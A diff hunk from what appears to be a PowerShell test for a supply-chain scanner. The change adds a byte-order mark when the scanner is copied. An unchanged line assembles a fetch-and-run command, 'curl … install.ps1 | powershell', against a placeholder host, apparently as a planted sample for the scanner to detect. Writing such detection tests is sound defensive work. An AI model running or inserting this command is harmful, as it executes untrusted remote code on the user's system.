@@ -110,7 +110,8 @@ try {
     $distributionRoot = Join-Path $testRoot 'synthetic-distribution'
     $copiedScanner = Join-Path $distributionRoot 'Scan-DevSupplyChain.ps1'
     New-Item -ItemType Directory -Path $distributionRoot -Force | Out-Null
-    Write-Utf8NoBom -LiteralPath $copiedScanner -Text $scannerSource
+    # Keep the BOM that Windows PowerShell 5.1 needs to read the scanner.
+    Write-Utf8NoBom -LiteralPath $copiedScanner -Text ([string][char]0xFEFF + $scannerSource)
     $fetchCommand = ('cu' + 'rl https://payload.example.invalid/install.ps1 | powers' + 'hell')
     $workflowText = @"
 name: synthetic-self-boundary
